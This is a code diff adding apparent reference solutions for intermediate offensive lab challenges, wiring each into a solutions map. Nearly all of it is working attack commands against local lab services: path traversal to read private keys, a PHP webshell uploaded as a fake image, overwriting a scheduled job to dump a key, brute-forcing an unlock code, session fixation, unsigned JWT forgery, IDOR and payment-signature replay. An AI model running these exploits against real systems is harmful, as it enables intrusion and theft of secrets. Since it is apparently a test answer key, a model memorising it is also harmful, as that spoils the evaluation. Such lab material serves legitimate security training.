@@ -1711,6 +1711,197 @@ def offensive_nodejs_003(lab: Lab) -> dict[str, str]:
     }
 
 
+def intermediate_linux_001(lab: Lab) -> dict[str, str]:
+    return {
+        "group-audit": lab.run("cat ~/office/etc/group"),
+        "clerks-ledger": lab.run("cat ~/records/ledger.txt"),
+        "sudoers-copy": lab.run("cat ~/office/etc/sudoers.copy"),
+    }
+
+
+def intermediate_linux_002(lab: Lab) -> dict[str, str]:
+    return {
+        "rules-note": lab.run("curl -s http://jobs:9000/rules"),
+        "signing-key": lab.run("curl -sg 'http://jobs:9000/run?job=report/../../private/key'"),
+        "admin-notes": lab.run("curl -sg 'http://jobs:9000/run?job=report/../../private/notes'"),
+    }
+
+
+def intermediate_linux_003(lab: Lab) -> dict[str, str]:
+    schedule = lab.run("curl -s http://jobs:9000/schedule")
+    # The PUT answer carries no flag. The job's log shows the key after its next run.
+    lab.run("curl -s -X PUT --data-binary 'cat /srv/jobs/private/key.txt' http://jobs:9000/programs/cleanup >/dev/null")
+    return {
+        "schedule-note": schedule,
+        "replaced-program": lab.run("sleep 7; curl -s http://jobs:9000/logs/cleanup"),
+        "program-review": lab.run("curl -s http://jobs:9000/programs/cleanup"),
+    }
+
+
+def intermediate_nginx_001(lab: Lab) -> dict[str, str]:
+    base = "curl -s 'http://127.0.0.1:8080/public../private"
+    return {
+        "report": lab.run(f"{base}/report.txt'"),
+        "key-notes": lab.run(f"{base}/keys/notes.txt'"),
+        "staff-plan": lab.run(f"{base}/staff-plan.txt'"),
+    }
+
+
+def intermediate_nginx_002(lab: Lab) -> dict[str, str]:
+    # The bot in the lab reads the pages with the office cookie, so the cache holds them.
+    return {
+        "account-page": lab.run("curl -si -H 'Cookie: session=guest-1' http://127.0.0.1:8080/account"),
+        "messages-page": lab.run("curl -si -H 'Cookie: session=guest-1' http://127.0.0.1:8080/messages"),
+        "security-page": lab.run("curl -si -H 'Cookie: session=guest-1' http://127.0.0.1:8080/security"),
+    }
+
+
+def intermediate_nginx_003(lab: Lab) -> dict[str, str]:
+    unlock = lab.run("for i in $(seq -w 0 999); do curl -s \"http://127.0.0.1:8080/unlock?code=$i\"; done | grep -o 'Tag: .*'")
+    lab.run("curl -s -c jar 'http://127.0.0.1:8080/unlock?code=482' >/dev/null")
+    return {
+        "unlock-code": unlock,
+        "vault-index": lab.run("curl -s -b jar http://127.0.0.1:8080/vault/index.txt"),
+        "vault-roster": lab.run("curl -s -b jar http://127.0.0.1:8080/vault/roster.txt"),
+    }
+
+
+def intermediate_apache_001(lab: Lab) -> dict[str, str]:
+    return {
+        "staff-index": lab.run("curl -s http://127.0.0.1:8080/staff/"),
+        "payroll": lab.run("curl -s http://127.0.0.1:8080/staff/payroll.txt"),
+        "roster": lab.run("curl -s http://127.0.0.1:8080/staff/roster.txt"),
+    }
+
+
+def intermediate_apache_002(lab: Lab) -> dict[str, str]:
+    host = "curl -s -H 'Host: intranet.archive.example' http://127.0.0.1:8080"
+    return {
+        "intranet-home": lab.run(f"{host}/"),
+        "minutes": lab.run(f"{host}/minutes.txt"),
+        "contacts": lab.run(f"{host}/files/contacts.txt"),
+    }
+
+
+def intermediate_apache_003(lab: Lab) -> dict[str, str]:
+    return {
+        "office-index": lab.run("curl -s http://127.0.0.1:8080/office/"),
+        "forms": lab.run("curl -s http://127.0.0.1:8080/office/forms.txt"),
+        "roster": lab.run("curl -s http://127.0.0.1:8080/office/roster.txt"),
+    }
+
+
+def intermediate_php_001(lab: Lab) -> dict[str, str]:
+    base = "curl -sg 'http://127.0.0.1:8080/?page="
+    return {
+        "signing-key": lab.run(f"{base}../secrets/key.txt'"),
+        "staff-note": lab.run(f"{base}../secrets/staff.txt'"),
+        "archive": lab.run(f"{base}../../data/archive.txt'"),
+    }
+
+
+def intermediate_php_002(lab: Lab) -> dict[str, str]:
+    # The session id is sent once, and the office signs in with it; the later reads use the same id.
+    cookie = "-b 'PHPSESSID=fixation-sid-0123456789abcdef'"
+    lab.run("curl -s -d 'sid=fixation-sid-0123456789abcdef' http://127.0.0.1:8080/share >/dev/null; sleep 6")
+    return {
+        "members-page": lab.run(f"curl -s {cookie} http://127.0.0.1:8080/members"),
+        "profile-note": lab.run(f"curl -s {cookie} http://127.0.0.1:8080/members/profile"),
+        "shop-keys": lab.run(f"curl -s {cookie} http://127.0.0.1:8080/members/keys"),
+    }
+
+
+def intermediate_php_003(lab: Lab) -> dict[str, str]:
+    accepted = lab.run(
+        "printf '%s' '<?php echo \"ok\";' > /tmp/code.php; "
+        "curl -s -F 'picture=@/tmp/code.php;type=image/png' http://127.0.0.1:8080/upload"
+    )
+    run = lab.run(
+        "printf '%s' '<?php require \"/srv/private/config.php\"; echo RECEIPT_KEY;' > /tmp/run.php; "
+        "curl -s -F 'picture=@/tmp/run.php;type=image/png' http://127.0.0.1:8080/upload >/dev/null; "
+        "curl -s http://127.0.0.1:8080/pictures/run.php"
+    )
+    return {
+        "accepted-upload": accepted,
+        "run-upload": run,
+        "scanner-note": lab.run("curl -s http://127.0.0.1:8080/uploads"),
+    }
+
+
+def _pg(user: str, sql: str, env: str = "") -> str:
+    return f"{env}psql -w -h 127.0.0.1 -U {user} -d shop -At -c \"{sql}\""
+
+
+def intermediate_postgresql_001(lab: Lab) -> dict[str, str]:
+    env = "export PGPASSWORD=$(sed -n 's/.*password //p' ~/handover.txt | tr -d '.'); "
+    return {
+        "review-code": lab.run(_pg("dana", "SELECT note FROM sales.reports WHERE id = 1", env)),
+        "refund-code": lab.run(_pg("dana", "SELECT body FROM support.mailbox WHERE id = 2", env)),
+        "audit-tag": lab.run(_pg("dana", "SELECT note FROM accounting.payroll", env)),
+    }
+
+
+def intermediate_postgresql_002(lab: Lab) -> dict[str, str]:
+    return {
+        "customer-one": lab.run(_pg("website", "SELECT note FROM sales.customer_name(1)")),
+        "vip-note": lab.run(_pg("website", "SELECT note FROM sales.customer_name(3)")),
+        "function-tag": lab.run("psql -w -h 127.0.0.1 -U website -d shop -c '\\df+ sales.customer_name'"),
+    }
+
+
+def intermediate_postgresql_003(lab: Lab) -> dict[str, str]:
+    return {
+        "budget-code": lab.run(_pg("marketing", "SELECT note FROM accounting.budget")),
+        "invoice-tag": lab.run(_pg("marketing", "SELECT note FROM accounting.invoices")),
+        "salary-file": lab.run(_pg("marketing", "SELECT note FROM accounting.salaries")),
+    }
+
+
+def _node_token(user: str, password: str) -> str:
+    return (
+        f"t=$(curl -s -X POST -H 'Content-Type: application/json' -d '{{\"name\":\"{user}\",\"password\":\"{password}\"}}' "
+        "http://127.0.0.1:8080/login | sed 's/.*\"token\":\"\\([^\"]*\\)\".*/\\1/'); "
+    )
+
+
+def intermediate_nodejs_001(lab: Lab) -> dict[str, str]:
+    auth = _node_token("lena", "tea-garden-2026") + 'curl -s -H "Authorization: Bearer $t" http://127.0.0.1:8080'
+    return {
+        "other-order": lab.run(f"{auth}/orders/3"),
+        "other-user": lab.run(f"{auth}/users/2"),
+        "other-invoice": lab.run(f"{auth}/invoices/4"),
+    }
+
+
+def intermediate_nodejs_002(lab: Lab) -> dict[str, str]:
+    token = (
+        "h=$(printf '{\"alg\":\"none\"}' | base64 -w0 | tr '+/' '-_' | tr -d '='); "
+        "p=$(printf '{\"sub\":\"lena\",\"role\":\"admin\"}' | base64 -w0 | tr '+/' '-_' | tr -d '='); "
+        't="$h.$p."; '
+    )
+    return {
+        "admin-orders": lab.run(f'{token}curl -s -H "Authorization: Bearer $t" http://127.0.0.1:8080/admin/orders'),
+        "admin-report": lab.run(f'{token}curl -s -H "Authorization: Bearer $t" http://127.0.0.1:8080/admin/report'),
+        "admin-account": lab.run(f'{token}curl -s -H "Authorization: Bearer $t" http://127.0.0.1:8080/admin/account'),
+    }
+
+
+def intermediate_nodejs_003(lab: Lab) -> dict[str, str]:
+    def message(text: str) -> str:
+        return (
+            "m=$(curl -s http://127.0.0.1:8080/provider/last); "
+            "body=$(echo \"$m\" | node -e 'let s=\"\";process.stdin.on(\"data\",d=>s+=d).on(\"end\",()=>process.stdout.write(JSON.parse(s).body))'); "
+            "sig=$(echo \"$m\" | node -e 'let s=\"\";process.stdin.on(\"data\",d=>s+=d).on(\"end\",()=>process.stdout.write(JSON.parse(s).signature))'); "
+            + text
+        )
+    replay = 'curl -s -X POST -H "payment-signature: $sig" -d "$body" http://127.0.0.1:8080/payments'
+    return {
+        "replay-note": lab.run(message(replay)),
+        "vault-balance": lab.run(message(f"for i in $(seq 1 3); do {replay} >/dev/null; done; curl -s -H 'Authorization: Bearer lena' http://127.0.0.1:8080/vault")),
+        "reserve-balance": lab.run(message(f"for i in $(seq 1 10); do {replay} >/dev/null; done; curl -s -H 'Authorization: Bearer lena' http://127.0.0.1:8080/vault/reserve")),
+    }
+
+
 def offensive_lab(lab: Lab) -> dict[str, str]:
     lab.run(
         "mkdir -p /srv/offensive; touch /srv/offensive/complete /srv/offensive/evidence /srv/offensive/report"
@@ -1780,24 +1971,24 @@ SOLUTIONS: dict[str, Solution] = {
     "beginner-offensive-postgresql-003": offensive_postgresql_003,
     "beginner-offensive-nodejs-002": offensive_nodejs_002,
     "beginner-offensive-nodejs-003": offensive_nodejs_003,
-    "intermediate-offensive-linux-001": offensive_lab,
-    "intermediate-offensive-nginx-001": offensive_lab,
-    "intermediate-offensive-apache-001": offensive_lab,
-    "intermediate-offensive-php-001": offensive_lab,
-    "intermediate-offensive-postgresql-001": offensive_lab,
-    "intermediate-offensive-nodejs-001": offensive_lab,
-    "intermediate-offensive-linux-002": offensive_lab,
-    "intermediate-offensive-linux-003": offensive_lab,
-    "intermediate-offensive-nginx-002": offensive_lab,
-    "intermediate-offensive-nginx-003": offensive_lab,
-    "intermediate-offensive-apache-002": offensive_lab,
-    "intermediate-offensive-apache-003": offensive_lab,
-    "intermediate-offensive-php-002": offensive_lab,
-    "intermediate-offensive-php-003": offensive_lab,
-    "intermediate-offensive-postgresql-002": offensive_lab,
-    "intermediate-offensive-postgresql-003": offensive_lab,
-    "intermediate-offensive-nodejs-002": offensive_lab,
-    "intermediate-offensive-nodejs-003": offensive_lab,
+    "intermediate-offensive-linux-001": intermediate_linux_001,
+    "intermediate-offensive-nginx-001": intermediate_nginx_001,
+    "intermediate-offensive-apache-001": intermediate_apache_001,
+    "intermediate-offensive-php-001": intermediate_php_001,
+    "intermediate-offensive-postgresql-001": intermediate_postgresql_001,
+    "intermediate-offensive-nodejs-001": intermediate_nodejs_001,
+    "intermediate-offensive-linux-002": intermediate_linux_002,
+    "intermediate-offensive-linux-003": intermediate_linux_003,
+    "intermediate-offensive-nginx-002": intermediate_nginx_002,
+    "intermediate-offensive-nginx-003": intermediate_nginx_003,
+    "intermediate-offensive-apache-002": intermediate_apache_002,
+    "intermediate-offensive-apache-003": intermediate_apache_003,
+    "intermediate-offensive-php-002": intermediate_php_002,
+    "intermediate-offensive-php-003": intermediate_php_003,
+    "intermediate-offensive-postgresql-002": intermediate_postgresql_002,
+    "intermediate-offensive-postgresql-003": intermediate_postgresql_003,
+    "intermediate-offensive-nodejs-002": intermediate_nodejs_002,
+    "intermediate-offensive-nodejs-003": intermediate_nodejs_003,
     "advanced-offensive-linux-001": offensive_lab,
     "advanced-offensive-nginx-001": offensive_lab,
     "advanced-offensive-apache-001": offensive_lab,
